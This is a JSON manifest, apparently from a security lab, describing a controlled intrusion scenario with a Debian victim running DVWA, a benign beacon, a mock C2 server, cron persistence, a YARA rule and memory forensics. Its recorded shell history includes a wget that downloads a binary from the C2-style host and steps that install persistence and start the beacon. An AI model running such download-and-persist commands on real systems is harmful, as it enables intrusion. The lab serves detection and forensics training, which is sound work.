@@ -1,0 +1,99 @@
+{
+  "scenario": "twin-controlled-v1-efi",
+  "label": "controlled scenario on EFI Debian 13 victim — benign beacon, mock C2, DVWA, never real malware",
+  "host": {
+    "boxd_machine": "twin-b",
+    "boxd_machine_id": "863009f0-f8d4-4f45-ba05-19f266905900",
+    "size": "16 vCPU / 32 GiB",
+    "region": "fra",
+    "virtax": "0.1.26",
+    "cluster_build": "8879778c328afbbf"
+  },
+  "victim": {
+    "machine_id": "mch_f404295b76f6d2215913",
+    "name": "p1-victim",
+    "ip": "10.64.0.3",
+    "kind": "efi",
+    "cpus": 2,
+    "memory_bytes": 2147483648,
+    "image": "Debian 13 (trixie) genericcloud amd64, customized by scripts/build-efi-image.sh (GRUB no5lvl, AVML 0.21.0, twin-collector, 10-all-ether.network)",
+    "image_sha256": "7da0709bf85bcf1580827113fc3b44cceb298dc6e27dfd02d9349633e366b6f5",
+    "kernel": "6.12.122+deb13-cloud-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.12.122-1 2026-12-15",
+    "cmdline_has_no5lvl": true,
+    "network": "p1-open",
+    "network_id": "net_681aab417ff113c5fbe3",
+    "egress_initial": "all",
+    "egress_final": "none (containment stage)"
+  },
+  "vuln_app": {
+    "app": "DVWA 2.5 (digininja/DVWA) — deliberately vulnerable OSS web app",
+    "swap_from": "OWASP Juice Shop (scenario/vuln_app/README.md documented fallback; the EFI Debian guest has no container runtime and 2 GiB RAM)",
+    "source_tarball": "https://github.com/digininja/DVWA/archive/refs/tags/2.5.tar.gz",
+    "source_sha256": "83a79f2ecb805117ef04f946d1e8b96332307073a3fa46d321ad07cc9a840b09",
+    "source_size_bytes": 857252,
+    "stack": "Apache 2.4.72 + PHP 8.4.29 + MariaDB 11.8.10",
+    "service_port": 8080,
+    "health_url": "http://127.0.0.1:8080/login.php",
+    "health_title": "Login :: Damn Vulnerable Web Application (DVWA)",
+    "db_credential_note": "lab-only credential set inside the disposable guest; not committed"
+  },
+  "beacon": {
+    "path": "/opt/beacon/beacon",
+    "sha256": "ee17247ab5777b52bf10b442805322c0bddcbde1134fa88487dd6e2f5136a2d3",
+    "size_bytes": 1057256,
+    "build": "gcc 13.3.0 -O2 -Wall -Wextra -Werror -static from scenario/beacon/beacon.c (static x86-64 ELF)",
+    "marker": "TWIN_BENIGN_BEACON_MARKER_7f3a9c",
+    "protocol": "TWIN-BENIGN-BEACON v1",
+    "running_process": "pid 13859 /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log (started 2026-12-29T21:52:33Z)",
+    "history_attempt_process": "pid 13842 --attempts 3 (from interactive bash history)",
+    "log": "/var/log/twin-beacon.log"
+  },
+  "persistence": {
+    "path": "/etc/cron.d/twin-beacon",
+    "sha256": "c5cc2d3cb172970dbc847606a29b01c338b5decfc0110287a3a35f1d8f6b8d49",
+    "note": "benign cron fixture installed; cron daemon not running (artifact only, avoids extra beacon spawns)"
+  },
+  "bash_history_ground_truth": [
+    "wget -qO /tmp/beacon http://10.64.0.2:4444/beacon",
+    "bash /tmp/persistence.sh",
+    "/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log",
+    "cat /etc/cron.d/twin-beacon"
+  ],
+  "mock_c2": {
+    "machine_id": "mch_ec47b5e04e5279dc9c08",
+    "name": "p1-c2",
+    "ip": "10.64.0.2",
+    "port": 4444,
+    "script": "scenario/mock_c2/mock_c2.py",
+    "sha256": "1c2260bb8020e2895b9262b3a28682a375b01eb9c82100018c8a88e235d53443",
+    "reply": "ACK TWIN-BENIGN-C2",
+    "log": "/var/log/mock_c2.jsonl",
+    "network": "p1-open",
+    "egress": "none"
+  },
+  "yara": {
+    "rule_file": "scenario/rules/twin_beacon.yar",
+    "sha256": "6dabc219073c0700bed9101842d227d7eee4120579e4a6a5b5c7246b695264bb",
+    "rule": "Twin_Benign_Beacon_Strings",
+    "strings": ["TWIN_BENIGN_BEACON_MARKER_7f3a9c", "TWIN-BENIGN-BEACON v1"]
+  },
+  "acquisition": {
+    "tool": "AVML",
+    "version": "0.21.0",
+    "sha256": "e75597dcdcaaa8475fdc61643effb050f72aaa9cff677c7271386a9781bf4460",
+    "source": "/proc/kcore"
+  },
+  "analysis": {
+    "analyst": "twin-b boxd host (not a separate analyst machine)",
+    "volatility": "2.28.2 (stock, venv ~/tf5/venv)",
+    "isf": "6.12.122+deb13-cloud-amd64.json",
+    "isf_sha256": "a4c9265a256f2c3b2da6f3b443ecd408c66d4146b0642c3c65315ca6a64054e7",
+    "yara": "yara 4.5.0 CLI"
+  },
+  "provenance_markers": {
+    "victim": "p1-victim-9c3f1a",
+    "c2": "p1-c2-4b7e2d",
+    "method": "systemd-run --setenv into /bin/sleep 100000; counted in memory dump (victim marker present, C2 marker absent)"
+  },
+  "topology_note": "p1-victim and p1-c2 share network p1-open; replay R1 is on a fresh isolated network per run (egress none), R2/R1b are forked onto p1-open (mock C2 same network; R2 egress all, R1b egress none). This deviates from the docs' separate victim-app network so the captured beacon has one fixed C2 IP reachable from both the original and R2/R1b; recorded honestly."
+}
